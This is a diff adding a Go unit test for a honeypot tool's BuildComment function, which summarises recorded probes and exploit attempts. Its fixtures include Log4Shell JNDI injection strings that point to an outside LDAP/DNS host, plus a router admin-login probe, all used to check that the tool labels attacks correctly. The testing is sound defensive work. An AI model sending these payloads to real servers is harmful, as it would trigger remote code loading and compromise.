@@ -219,3 +219,30 @@ func TestBuildCommentFirewall(t *testing.T) {
 		t.Fatalf("comment = %s", got)
 	}
 }
+
+func TestBuildCommentHTTPDecoy(t *testing.T) {
+	labels := map[int]string{8088: "8088/http", 2222: "2222/ssh"}
+	evs := []store.EventRow{
+		row("honeypot", "probe", 0, func(r *store.EventRow) { r.Port = 8088; r.Detail = `GET / HTTP/1.1` }),
+		row("honeypot", "exploit", 3, func(r *store.EventRow) {
+			r.Port = 8088
+			r.Detail = `GET /?x=${jndi:ldap://198.51.100.1/a} HTTP/1.1\nUser-Agent: Mozilla/5.0`
+		}),
+		row("honeypot", "exploit", 6, func(r *store.EventRow) {
+			r.Port = 8088
+			r.Detail = `GET /?y=${jndi:dns://198.51.100.1/b} HTTP/1.1`
+		}),
+		row("honeypot", "exploit", 9, func(r *store.EventRow) { r.Port = 8088; r.Detail = `GET /boaform/admin/formLogin HTTP/1.1` }),
+		row("honeypot", "probe", 12, func(r *store.EventRow) { r.Port = 2222; r.Detail = `SSH-2.0-Go\r\n` }),
+	}
+	got := BuildComment(evs, CommentOptions{PortLabel: func(p int) string { return labels[p] }})
+	for _, want := range []string{
+		"exploit attempts: Log4Shell (x2), router/IoT exploit",
+		`exploit attempt on 8088/http: "GET /?x=${jndi:ldap://198.51.100.1/a} HTTP/1.1\nUser-Agent: Mozilla/5.0"`,
+		`sent on 2222/ssh: "SSH-2.0-Go\r\n"`,
+	} {
+		if !strings.Contains(got, want) {
+			t.Errorf("missing %q in:\n%s", want, got)
+		}
+	}
+}
